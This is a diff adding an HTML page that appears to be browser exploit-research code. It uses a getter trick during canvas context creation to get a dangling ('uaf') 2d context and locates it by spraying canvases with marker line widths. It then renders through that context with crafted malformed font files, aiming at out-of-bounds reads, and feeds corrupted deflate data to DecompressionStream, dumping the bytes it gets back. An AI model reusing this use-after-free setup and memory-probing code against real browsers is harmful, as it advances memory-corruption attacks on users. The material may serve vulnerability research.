@@ -1,0 +1,337 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S20F</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:90vh;overflow-y:auto"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+
+function setup(){
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx) return null;
+  var sprayCtxs=[];var sprayCanvases=[];
+  for(var i=0;i<10;i++){
+    var c=document.createElement("canvas");c.width=64;c.height=64;
+    var ctx=c.getContext("2d");ctx.lineWidth=8800+i;
+    sprayCtxs.push(ctx);sprayCanvases.push(c);
+  }
+  var lw=dCtx.lineWidth;
+  if(lw<8800||lw>=8810) return null;
+  var idx=lw-8800;
+  return {dCtx:dCtx,vCtx:sprayCtxs[idx],vCanvas:sprayCanvases[idx]};
+}
+
+// Render text with font and return pixel hash + nonzero count
+function renderFont(ctx, fontName, size){
+  ctx.fillStyle="#000000";
+  ctx.fillRect(0,0,64,64);
+  ctx.fillStyle="#ffffff";
+  ctx.font=size+"px '"+fontName+"'";
+  ctx.fillText("AAAA", 2, 40);
+  var id=ctx.getImageData(0,0,64,64);
+  var nonzero=0;var hash=0;var sample=[];
+  for(var i=0;i<id.data.length;i+=4){
+    var r=id.data[i],g=id.data[i+1],b=id.data[i+2];
+    if(r>0||g>0||b>0){
+      nonzero++;
+      hash=(hash*31+r+g*256+b*65536)|0;
+      if(sample.length<5){
+        var px=i/4;
+        sample.push("["+px%64+","+Math.floor(px/64)+"]="+r+","+g+","+b);
+      }
+    }
+  }
+  return {nonzero:nonzero,hash:hash,sample:sample};
+}
+
+function loadFont(name, url, cb){
+  try{
+    var face=new FontFace(name, "url("+url+")");
+    face.load().then(function(){
+      document.fonts.add(face);
+      cb(true);
+    }).catch(function(e){
+      cb(false, e.message);
+    });
+  }catch(e){cb(false, e.message);}
+}
+
+var fontFiles=[
+  {name:"FValid",   file:"/crafted/font-valid.ttf",        desc:"valid baseline"},
+  {name:"FLocaOOB", file:"/crafted/font-loca-oob.ttf",     desc:"loca past glyf"},
+  {name:"FContour", file:"/crafted/font-contour-oob.ttf",  desc:"wrong contour count"},
+  {name:"FHmtx",    file:"/crafted/font-hmtx-short.ttf",   desc:"hmtx short"},
+  {name:"FComp",    file:"/crafted/font-composite-oob.ttf", desc:"composite OOB"},
+  {name:"FHuge",    file:"/crafted/font-huge-points.ttf",   desc:"huge maxPoints"},
+];
+
+function go(){
+document.getElementById("b").style.display="none";
+L("=== S20F: Crafted Fonts + DecompressionStream ===");
+
+var uaf=setup();
+if(!uaf){L("FAIL: no alias");return;}
+L("alias OK");
+
+// === Part 1: Font tests ===
+L("--- FONTS ---");
+
+var idx=0;
+function nextFont(){
+  if(idx>=fontFiles.length){testDecomp();return;}
+  var f=fontFiles[idx];
+  idx++;
+  L("F"+idx+": loading "+f.name+" ("+f.desc+")...");
+  loadFont(f.name, f.file, function(ok, err){
+    if(!ok){
+      L("F"+idx+": LOAD FAIL: "+err);
+      nextFont();
+      return;
+    }
+    L("F"+idx+": loaded OK");
+    try{
+      var r=renderFont(uaf.dCtx, f.name, 24);
+      L("F"+idx+": nonzero="+r.nonzero+" hash="+r.hash);
+      for(var i=0;i<r.sample.length;i++) L("F"+idx+": "+r.sample[i]);
+
+      // Also render at large size
+      var r2=renderFont(uaf.dCtx, f.name, 48);
+      L("F"+idx+"@48: nonzero="+r2.nonzero+" hash="+r2.hash);
+
+      // Compare: if corrupted font produces different pixel pattern than valid,
+      // it might be reading OOB data
+      if(idx>1 && r.nonzero>0){
+        // Render valid font for comparison
+        var rv=renderFont(uaf.dCtx, "FValid", 24);
+        L("F"+idx+": vs valid: nonzero_diff="+(r.nonzero-rv.nonzero)+" hash_match="+(r.hash===rv.hash));
+      }
+    }catch(e){L("F"+idx+": render err: "+e.message);}
+    nextFont();
+  });
+}
+nextFont();
+}
+
+function testDecomp(){
+  // === Part 2: DecompressionStream ===
+  L("--- DECOMPRESSION ---");
+
+  // Test 1: Valid deflate
+  L("D1: valid deflate...");
+  try{
+    if(typeof DecompressionStream==="undefined"){L("D: DecompressionStream NOT available");testMisc();return;}
+
+    // Create valid deflate data for "Hello World"
+    var enc=new TextEncoder();
+    new Response(
+      new Blob([enc.encode("Hello World ABCDEFGHIJ 1234567890")])
+        .stream()
+        .pipeThrough(new CompressionStream("deflate"))
+    ).arrayBuffer().then(function(compressed){
+      L("D1: compressed "+compressed.byteLength+" bytes");
+
+      // Decompress back
+      new Response(
+        new Blob([compressed])
+          .stream()
+          .pipeThrough(new DecompressionStream("deflate"))
+      ).text().then(function(text){
+        L("D1: decompressed: '"+text.substring(0,40)+"' len="+text.length);
+      }).catch(function(e){L("D1: decomp err: "+e.message);});
+    }).catch(function(e){L("D1: comp err: "+e.message);});
+
+    // Test 2: Crafted deflate — truncated stream
+    L("D2: truncated deflate...");
+    try{
+      var bad1=new Uint8Array([0x78, 0x9C, 0x4B, 0x4C]); // partial deflate
+      new Response(
+        new Blob([bad1]).stream().pipeThrough(new DecompressionStream("deflate"))
+      ).arrayBuffer().then(function(buf){
+        L("D2: truncated OK!? len="+buf.byteLength);
+        var v=new Uint8Array(buf);
+        var dump="";
+        for(var i=0;i<Math.min(v.length,32);i++) dump+=hexbyte(v[i])+" ";
+        L("D2: data="+dump);
+      }).catch(function(e){L("D2: "+e.message);});
+    }catch(e){L("D2: "+e.message);}
+
+    // Test 3: Crafted deflate — back-reference past start
+    L("D3: bad back-ref...");
+    try{
+      // Deflate block with a distance code that references past the start of output
+      // Raw deflate (no zlib header): final block, fixed Huffman
+      // 0x03 0x00 = empty stored block (final)
+      // Let's try a more interesting crafted stream
+      var bad2=new Uint8Array([
+        0x78, 0x9C,  // zlib header (deflate, level default)
+        0x63, 0x60, 0x60, 0x60,  // some deflate data
+        0x00, 0x00, 0x00, 0x01, 0x00, 0x01  // adler32
+      ]);
+      new Response(
+        new Blob([bad2]).stream().pipeThrough(new DecompressionStream("deflate"))
+      ).arrayBuffer().then(function(buf){
+        L("D3: back-ref OK len="+buf.byteLength);
+        var v=new Uint8Array(buf);
+        var dump="";
+        for(var i=0;i<Math.min(v.length,32);i++) dump+=hexbyte(v[i])+" ";
+        L("D3: data="+dump);
+      }).catch(function(e){L("D3: "+e.message);});
+    }catch(e){L("D3: "+e.message);}
+
+    // Test 4: "gzip" format
+    L("D4: gzip format...");
+    try{
+      new Response(
+        new Blob([enc.encode("Test gzip data")])
+          .stream()
+          .pipeThrough(new CompressionStream("gzip"))
+      ).arrayBuffer().then(function(gz){
+        L("D4: gzip compressed "+gz.byteLength+" bytes");
+        // Decompress with wrong format
+        try{
+          new Response(
+            new Blob([gz]).stream().pipeThrough(new DecompressionStream("deflate"))
+          ).arrayBuffer().then(function(buf){
+            L("D4: gzip-as-deflate len="+buf.byteLength);
+          }).catch(function(e){L("D4: gzip-as-deflate err: "+e.message);});
+        }catch(e){L("D4: "+e.message);}
+      }).catch(function(e){L("D4: "+e.message);});
+    }catch(e){L("D4: "+e.message);}
+
+    // Test 5: Huge decompression ratio (zip bomb)
+    L("D5: zip bomb (small)...");
+    try{
+      // Create 10KB of zeros, compress, decompress
+      var zeros=new Uint8Array(10240);
+      new Response(
+        new Blob([zeros]).stream().pipeThrough(new CompressionStream("deflate"))
+      ).arrayBuffer().then(function(comp){
+        L("D5: 10KB zeros compressed to "+comp.byteLength+" bytes");
+        new Response(
+          new Blob([comp]).stream().pipeThrough(new DecompressionStream("deflate"))
+        ).arrayBuffer().then(function(dec){
+          L("D5: decompressed back to "+dec.byteLength+" bytes");
+          var v=new Uint8Array(dec);
+          var nz=0;
+          for(var i=0;i<v.length;i++) if(v[i]!==0) nz++;
+          L("D5: nonzero="+nz+" (should be 0)");
+        }).catch(function(e){L("D5: decomp err: "+e.message);});
+      }).catch(function(e){L("D5: comp err: "+e.message);});
+    }catch(e){L("D5: "+e.message);}
+
+    // Test 6: Corrupt compressed data (flip bits)
+    L("D6: corrupted deflate...");
+    try{
+      new Response(
+        new Blob([enc.encode("ABCDEFGHIJKLMNOPQRSTUVWXYZ".repeat(10))])
+          .stream()
+          .pipeThrough(new CompressionStream("deflate"))
+      ).arrayBuffer().then(function(comp){
+        // Flip some bits in the middle of compressed data
+        var arr=new Uint8Array(comp);
+        var corrupted=new Uint8Array(arr.length);
+        corrupted.set(arr);
+        // Corrupt bytes in deflate payload (skip zlib header)
+        for(var i=4;i<Math.min(arr.length-4,20);i++){
+          corrupted[i]=corrupted[i]^0xFF;
+        }
+        new Response(
+          new Blob([corrupted]).stream().pipeThrough(new DecompressionStream("deflate"))
+        ).arrayBuffer().then(function(dec){
+          L("D6: corrupted decomp OK!? len="+dec.byteLength);
+          var v=new Uint8Array(dec);
+          var dump="";
+          for(var i=0;i<Math.min(v.length,64);i++) dump+=hexbyte(v[i])+" ";
+          L("D6: data="+dump);
+        }).catch(function(e){L("D6: "+e.message);});
+      }).catch(function(e){L("D6: "+e.message);});
+    }catch(e){L("D6: "+e.message);}
+  }catch(e){L("D: "+e.message);}
+
+  setTimeout(testMisc, 3000);
+}
+
+function testMisc(){
+  // === Part 3: CSS calc extreme + getComputedStyle ===
+  L("--- CSS MISC ---");
+
+  // Test: CSS calc with extreme values
+  try{
+    var div=document.createElement("div");
+    div.style.cssText="position:absolute;width:calc(1px * 1e308);height:10px;background:red;";
+    document.body.appendChild(div);
+    var cs=getComputedStyle(div);
+    L("M1: calc(1e308) width="+cs.width);
+    document.body.removeChild(div);
+  }catch(e){L("M1: "+e.message);}
+
+  // Test: CSS var() circular reference
+  try{
+    var div2=document.createElement("div");
+    div2.style.setProperty("--a","var(--b)");
+    div2.style.setProperty("--b","var(--a)");
+    div2.style.width="var(--a, 100px)";
+    document.body.appendChild(div2);
+    var cs2=getComputedStyle(div2);
+    L("M2: circular var() width="+cs2.width);
+    document.body.removeChild(div2);
+  }catch(e){L("M2: "+e.message);}
+
+  // Test: innerHTML with deeply nested tags
+  try{
+    var nest="";
+    for(var i=0;i<200;i++) nest+="<div>";
+    nest+="X";
+    for(var i=0;i<200;i++) nest+="</div>";
+    var div3=document.createElement("div");
+    div3.innerHTML=nest;
+    L("M3: 200-deep innerHTML OK, childNodes="+div3.childNodes.length);
+    div3=null;
+  }catch(e){L("M3: "+e.message);}
+
+  // Test: DOM adoption with event re-entrancy
+  try{
+    var iframe=document.createElement("iframe");
+    iframe.srcdoc="<html><body></body></html>";
+    document.body.appendChild(iframe);
+    setTimeout(function(){
+      try{
+        var iframeDoc=iframe.contentDocument;
+        var node=document.createElement("div");
+        node.textContent="test";
+        // Adopt node into iframe document
+        var adopted=iframeDoc.adoptNode(node);
+        L("M4: adoptNode OK, ownerDocument match="+(adopted.ownerDocument===iframeDoc));
+
+        // adoptNode with MutationObserver
+        var mo=new MutationObserver(function(mutations){
+          L("M4: mutation fired: "+mutations.length+" records");
+        });
+        mo.observe(document.body, {childList:true, subtree:true});
+
+        var node2=document.createElement("span");
+        document.body.appendChild(node2);
+        iframeDoc.adoptNode(node2); // should trigger removal mutation
+        L("M4: adopt from live DOM OK");
+
+        mo.disconnect();
+        document.body.removeChild(iframe);
+      }catch(e){L("M4: "+e.message);}
+      L("=== S20F DONE ===");
+    }, 500);
+  }catch(e){L("M4: "+e.message);L("=== S20F DONE ===");}
+}
+</script>
+</body>
+</html>
